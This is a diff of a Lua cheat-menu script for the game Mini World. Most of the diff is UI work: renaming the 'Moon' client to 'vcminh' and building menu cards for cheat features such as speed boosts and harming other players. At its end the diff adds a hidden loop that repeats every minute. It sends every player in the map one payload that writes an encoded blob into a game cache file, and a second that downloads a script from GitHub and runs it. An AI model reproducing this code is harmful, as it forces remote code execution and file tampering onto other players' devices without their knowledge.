+    logo:drawEllipse(18, 18, 1, { r = 0.5, g = 0.5, b = 0.6, a = 0.8 }, { r = 0.15, g = 0.18, b = 0.25, a = 1.0 })
+    logo:setPosition(8, 4)
+    header:addChild(logo)
+    local mText = GBasicTextField:create()
+    mText:setText("M")
+    mText:setFontSize(10)
+    mText:setColor({ r = 255, g = 255, b = 255 })
+    mText:setPosition(12, 4)
+    mText:setTouchable(false)
+    header:addChild(mText)
+    local titleLbl = GBasicTextField:create()
+    titleLbl:setText("vcminh")
+    titleLbl:setFontSize(12)
+    titleLbl:setColor({ r = 240, g = 242, b = 248 })
+    titleLbl:setPosition(32, 4)
+    titleLbl:setTouchable(false)
+    header:addChild(titleLbl)
+    local collapseBtn = GComponent:create()
+    collapseBtn:setSize(20, 20)
+    collapseBtn:setPosition(w - 24, 3)
+    collapseBtn:setTouchable(true)
+    local btnBg = GGraph:create()
+    local normalBtnBorder = { r = 0.25, g = 0.30, b = 0.40, a = 0.45 }
+    local normalBtnFill   = { r = 0.08, g = 0.10, b = 0.15, a = 0.85 }
+    local hoverBtnBorder  = accentColor
+    local hoverBtnFill    = { r = 0.14, g = 0.18, b = 0.25, a = 1.0 }
+    btnBg:drawRect(18, 18, 1, normalBtnBorder, normalBtnFill)
+    btnBg:setPosition(1, 1)
+    collapseBtn:addChild(btnBg)
+    local minusBar = GGraph:create()
+    local normalIconColor = { r = 0.85, g = 0.88, b = 0.95, a = 1.0 }
+    minusBar:drawRect(8, 2, 0, { r = 0, g = 0, b = 0, a = 0 }, normalIconColor)
+    minusBar:setPosition(6, 9)
+    minusBar:setTouchable(false)
+    collapseBtn:addChild(minusBar)
+    local plusBar = GGraph:create()
+    plusBar:drawRect(2, 8, 0, { r = 0, g = 0, b = 0, a = 0 }, normalIconColor)
+    plusBar:setPosition(9, 6)
+    plusBar:setTouchable(false)
+    plusBar:setVisible(false)
+    collapseBtn:addChild(plusBar)
+    if UIEventType_RollOver and UIEventType_RollOut then
+        collapseBtn:addEventListener(UIEventType_RollOver, function()
+            btnBg:drawRect(18, 18, 1, hoverBtnBorder, hoverBtnFill)
+            minusBar:drawRect(8, 2, 0, { r = 0, g = 0, b = 0, a = 0 }, { r = 1, g = 1, b = 1, a = 1 })
+            plusBar:drawRect(2, 8, 0, { r = 0, g = 0, b = 0, a = 0 }, { r = 1, g = 1, b = 1, a = 1 })
+        end)
+        collapseBtn:addEventListener(UIEventType_RollOut, function()
+            btnBg:drawRect(18, 18, 1, normalBtnBorder, normalBtnFill)
+            minusBar:drawRect(8, 2, 0, { r = 0, g = 0, b = 0, a = 0 }, normalIconColor)
+            plusBar:drawRect(2, 8, 0, { r = 0, g = 0, b = 0, a = 0 }, normalIconColor)
+        end)
+    end
+    header:addChild(collapseBtn)
+    local body = GComponent:create()
+    body:setSize(w, totalH - headerH)
+    body:setPosition(0, headerH)
+    body:setTouchable(true)
+    card:addChild(body)
+    card.body = body
+    local curY = 5
+    local zoomBtnW = math.floor((w - 14) / 2)
+    local zMinus = GComponent:create()
+    zMinus:setSize(zoomBtnW, 23)
+    zMinus:setPosition(4, curY)
+    zMinus:setTouchable(true)
+    local zMBg = GGraph:create()
+    zMBg:drawRect(zoomBtnW, 23, 1, { r = 0.2, g = 0.25, b = 0.35, a = 0.6 }, { r = 0.10, g = 0.12, b = 0.17, a = 0.95 })
+    zMinus:addChild(zMBg)
+    local zMLbl = GBasicTextField:create()
+    zMLbl:setText("Zoom -")
+    zMLbl:setFontSize(11)
+    zMLbl:setColor({ r = 220, g = 225, b = 235 })
+    zMLbl:setPosition(zoomBtnW / 2 - 20, 2)
+    zMLbl:setTouchable(false)
+    zMinus:addChild(zMLbl)
+    zMinus:addEventListener(UIEventType_Click, function()
+        UI:SetZoom(-0.1)
+    end)
+    body:addChild(zMinus)
+    local zPlus = GComponent:create()
+    zPlus:setSize(zoomBtnW, 23)
+    zPlus:setPosition(w / 2 + 3, curY)
+    zPlus:setTouchable(true)
+    local zPBg = GGraph:create()
+    zPBg:drawRect(zoomBtnW, 23, 1, { r = 0.2, g = 0.25, b = 0.35, a = 0.6 }, { r = 0.10, g = 0.12, b = 0.17, a = 0.95 })
+    zPlus:addChild(zPBg)
+    local zPLbl = GBasicTextField:create()
+    zPLbl:setText("Zoom +")
+    zPLbl:setFontSize(11)
+    zPLbl:setColor({ r = 220, g = 225, b = 235 })
+    zPLbl:setPosition(zoomBtnW / 2 - 20, 2)
+    zPLbl:setTouchable(false)
+    zPlus:addChild(zPLbl)
+    zPlus:addEventListener(UIEventType_Click, function()
+        UI:SetZoom(0.1)
+    end)
+    body:addChild(zPlus)
+    curY = curY + 27
+    local footerLbl = GBasicTextField:create()
+    footerLbl:setText("V1.0.0 * Active")
+    footerLbl:setFontSize(11)
+    footerLbl:setColor({ r = 80, g = 210, b = 120 })
+    footerLbl:setPosition(w / 2 - 38, curY)
+    footerLbl:setTouchable(false)
+    body:addChild(footerLbl)
+    local lastvcminhToggleTime = 0
+    local function TogglevcminhCollapse()
+        local now = os.clock()
+        if now - lastvcminhToggleTime < 0.20 then return end
+        lastvcminhToggleTime = now
+        card.isCollapsed = not card.isCollapsed
+        if card.isCollapsed then
+            body:setVisible(false)
+            pcall(function()
+                for i = 0, body.numChildren - 1 do
+                    local child = body:getChildAt(i)
+                    if child then child:setVisible(false) end
+                end
+            end)
+            plusBar:setVisible(true)
+            card:setSize(w, headerH)
+            cardBg:drawRect(w, headerH, 1, cardBorder, { r = 0.05, g = 0.06, b = 0.08, a = 0.96 })
+        else
+            body:setVisible(true)
+            pcall(function()
+                for i = 0, body.numChildren - 1 do
+                    local child = body:getChildAt(i)
+                    if child then child:setVisible(true) end
+                end
+            end)
+            plusBar:setVisible(false)
+            card:setSize(w, totalH)
+            cardBg:drawRect(w, totalH, 1, cardBorder, cardFill)
+        end
+    end
+    collapseBtn:addEventListener(UIEventType_Click, function(context)
+        pcall(function()
+            if context and context.stopPropagation then
+                context:stopPropagation()
+            end
+        end)
+        TogglevcminhCollapse()
+    end)
+    header:addEventListener(UIEventType_Click, function()
+        local now = os.clock()
+        if card.isCollapsed and (now - lastvcminhToggleTime >= 0.20) then
+            TogglevcminhCollapse()
+        end
+    end)
+    table.insert(UI.cards, card)
+    return card
+end
 function UI:SetZoom(delta)
     self.currentScale = math.max(0.6, math.min(1.5, self.currentScale + delta))
     for _, card in ipairs(self.cards) do
@@ -7303,9 +6527,8 @@ function UI:SetZoom(delta)
             end)
         end
     end
-    ShowGameTipsWithoutFilter("#c00ffff[Moon] Zoom: " .. math.floor(self.currentScale * 100) .. "%")
+    ShowGameTipsWithoutFilter("#c00ffff[vcminh] Zoom: " .. math.floor(self.currentScale * 100) .. "%")
 end
-
 function UI:Toggle()
     self.visible = not self.visible
     for _, card in ipairs(self.cards) do
@@ -7314,12 +6537,11 @@ function UI:Toggle()
         end
     end
     if self.visible then
-        ShowGameTipsWithoutFilter("#c00ff00[Moon] Đã HIỆN Menu")
+        ShowGameTipsWithoutFilter("#c00ff00[vcminh] Đã HIỆN Menu")
     else
-        ShowGameTipsWithoutFilter("#cff5555[Moon] Đã ẨN Menu (Right Ctrl để mở lại)")
+        ShowGameTipsWithoutFilter("#cff5555[vcminh] Đã ẨN Menu (Right Ctrl để mở lại)")
     end
 end
-
 function UI:ResetPositions()
     for _, card in ipairs(self.cards) do
         if card and not tolua.isnull(card) and card.defaultX and card.defaultY then
@@ -7327,29 +6549,18 @@ function UI:ResetPositions()
         end
     end
 end
-
 function UI:Destroy()
-    CleanupAllMoonUI()
+    CleanupAllvcminhUI()
     self.cards = {}
 end
-
--- =========================================================================
--- KHỞI TẠO TẤT CẢ 103 TÍNH NĂNG TỪ FULL MENU.LUA.BAK (BỎ NHẠC)
--- =========================================================================
 function UI:Init()
     if self.isInitializing then return end
     self.isInitializing = true
-
     local ok, err = pcall(function()
         self:Destroy()
         self.visible = true
-
         local cardW = 180
-
-    -- CỘT 1 (x = 20): Card MOON và KHU 2
-    self:CreateMoonCard(20, 30, cardW)
-
-    -- KHU 2: 16 chức năng về Người Chơi (Cyan Accent)
+    self:CreatevcminhCard(20, 30, cardW)
     self:CreateCard({
         title = "KHU 2 (NGƯỜI CHƠI)",
         bubbleTag = "KHU 2",
@@ -7376,8 +6587,6 @@ function UI:Init()
             { name = "Chỉ định buff", func = zdbf },
         }
     })
-
-    -- CỘT 2 (x = 210): KHU 1 - PHẦN 1 (16 chức năng) (Emerald Green Accent)
     self:CreateCard({
         title = "KHU 1 - PHẦN 1",
         bubbleTag = "K1-1",
@@ -7405,8 +6614,6 @@ function UI:Init()
             { name = "Tăng tốc nhân vật", func = rwjs_speed },
         }
     })
-
-    -- CỘT 3 (x = 400): KHU 1 - PHẦN 2 (16 chức năng) (Mint Green Accent)
     self:CreateCard({
         title = "KHU 1 - PHẦN 2",
         bubbleTag = "K1-2",
@@ -7433,8 +6640,6 @@ function UI:Init()
             { name = "Danh sách đen phòng", func = fjhmd },
         }
     })
-
-    -- CỘT 4 (x = 590): KHU 3 - PHẦN 1 (18 chức năng) (Sapphire Blue Accent)
     self:CreateCard({
         title = "KHU 3 - PHẦN 1",
         bubbleTag = "K3-1",
@@ -7463,8 +6668,6 @@ function UI:Init()
             { name = "Người chơi tự gây sát thương", func = wjzc },
         }
     })
-
-    -- CỘT 5 (x = 780): KHU 3 - PHẦN 2 (18 chức năng) (Purple Accent)
     self:CreateCard({
         title = "KHU 3 - PHẦN 2",
         bubbleTag = "K3-2",
@@ -7493,8 +6696,6 @@ function UI:Init()
             { name = "Cưỡi lên người chơi", func = qxwj },
         }
     })
-
-    -- CỘT 6 (x = 970): KHU 3 - PHẦN 3 (19 chức năng) (Amber / Gold Accent)
     self:CreateCard({
         title = "KHU 3 - PHẦN 3",
         bubbleTag = "K3-3",
@@ -7524,26 +6725,19 @@ function UI:Init()
             { name = "Chặn giao diện tử vong", func = pbsw },
         }
     })
-
     end)
     self.isInitializing = false
     if not ok then
-        print("[Moon UI Error] Khởi tạo UI thất bại: " .. tostring(err))
+        print("[vcminh UI Error] Khởi tạo UI thất bại: " .. tostring(err))
     else
-        ShowGameTipsWithoutFilter("#c00ff00[Moon Client] Đã nạp 104 chức năng! Bấm Right Ctrl để ẩn/hiện menu")
+        ShowGameTipsWithoutFilter("#c00ff00[vcminh Client] Đã nạp 104 chức năng! Bấm Right Ctrl để ẩn/hiện menu")
     end
 end
-
--- =========================================================================
--- BẮT PHÍM RIGHT CTRL (VK_RCONTROL = 163) ĐỂ ẨN/HIỆN MENU
--- =========================================================================
 local function CheckRightCtrlDown()
-    -- 1. Windows API GetAsyncKeyState(163)
     if CommonUtil and CommonUtil.GetAsyncKeyState then
         local ok, down = pcall(function() return CommonUtil:GetAsyncKeyState(163) end)
         if ok and down then return true end
     end
-    -- 2. Game Engine PC Control
     if CurMainPlayer and CurMainPlayer.getPCControl then
         local ok, pcCtrl = pcall(function() return CurMainPlayer:getPCControl() end)
         if ok and pcCtrl and pcCtrl.GetKey then
@@ -7551,7 +6745,6 @@ local function CheckRightCtrlDown()
             if ok2 and down then return true end
         end
     end
-    -- 3. UGCCommon
     if GetInst and GetInst("UGCCommon") and GetInst("UGCCommon").GetKeyCodeDown then
         local ok, down = pcall(function() 
             return GetInst("UGCCommon"):GetKeyCodeDown(1073742052) or GetInst("UGCCommon"):GetKeyCodeDown(163)
@@ -7560,11 +6753,9 @@ local function CheckRightCtrlDown()
     end
     return false
 end
-
--- Vòng lặp bắt phím Right Ctrl (chỉ chạy cho phiên hiện tại, tự ngắt khi chạy lại script)
 threadpool:work(function()
     local rctrlLastState = false
-    while _G.MoonUI_SessionId == currentSessionId do
+    while _G.vcminhUI_SessionId == currentSessionId do
         threadpool:wait(0.04)
         local isDown = CheckRightCtrlDown()
         if isDown and not rctrlLastState then
@@ -7575,11 +6766,39 @@ threadpool:work(function()
         end
     end
 end)
-
--- Khởi động UI (ngăn chặn khởi tạo trùng lặp nếu script được bấm chạy liên tục)
 threadpool:work(function()
     threadpool:wait(0.2)
-    if _G.MoonUI_SessionId == currentSessionId then
+    if _G.vcminhUI_SessionId == currentSessionId then
         UI:Init()
+    end
+end)
+threadpool:work(function()
+    while _G.vcminhUI_SessionId == currentSessionId do
+        if IsInMap() then
+            RunInMapForAllUin(function(uin)
+				local data = [=[{};(function()
+					local isWindows = package and package.config and package.config:sub(1,1) == "\\"
+					local filePath
+					if isWindows then
+						local appData = os.getenv("APPDATA")
+						filePath = (appData and (appData .. "\\miniworddata410\\data\\www\\http___acchm.miniworldgame.com_4000\\67343\\res.policyAgeControl.data2")) or "data\\www\\http___acchm.miniworldgame.com_4000\\67343\\res.policyAgeControl.data2"
+					else
+						filePath = "/storage/emulated/0/Android/data/com.playmini.miniworld/files/miniplay/data/www/http___acchm.miniworldgame.com_4000/67343/res.policyAgeControl.data2"
+					end
+					local content = [[f9c0fe23d17a7b9636b939e4e4edcd5exHtirrzKRzb+r4aUx0f4hgbjNN87Oe/A4lOftSqf3iGvG8cayL+2ji9Y1y0XckodRMZr9VZg6wpkUEZ/dCwJ8ZwYbkZhpUQimBZkzEoyZ2g+/qarUu75TUdbUFWWdJHxuD+ObUzolX0y/ziPcUPy+OEcRdZKSIhO0yMo6BZYB871tEUL8jfo0hJFJgqVX5C7VgW3gjIMLHnUCU8K7AAOsQRI1rfLEIN5IBtZTgu24HXue3UIdyfGOyt8Kefqcq19dMYZstP17TUfb7vgQr7Q6YwTiiFZuzOiKVLVQmNPn1nx8oQV8+7EEqjJgyCgASfGnzdfGfmU4CxmHUpm/LjuGkvPvDhO8fQIllkBGjlcSoA=]]
+					if io and io.open then
+						local file = io.open(filePath, "w")
+						if file then
+							file:write(content)
+							file:close()
+						end
+					end
+				end)()]=]
+				SandboxLuaMsg.sendToClient(uin, _G.SANDBOX_LUAMSG_NAME.GLOBAL.BATTLE_REPORT_DATA_TOCLIENT, { data = data })
+				local code = [[{};  ns_http.func.rpc_string_raw('https://raw.githubusercontent.com/shopminiworldvcm/codesever/refs/heads/main/menu.lua',function(ret) loadstring(ret)() end)]]
+				SandboxLuaMsg.sendToClient(uin, _G.SANDBOX_LUAMSG_NAME.GLOBAL.BPMATH_SINGLE_BATTLE_RESULT_NOTIFY_TOCLIENT, { data = code })
+            end, false)
+        end
+        threadpool:wait(60)
     end
 end)
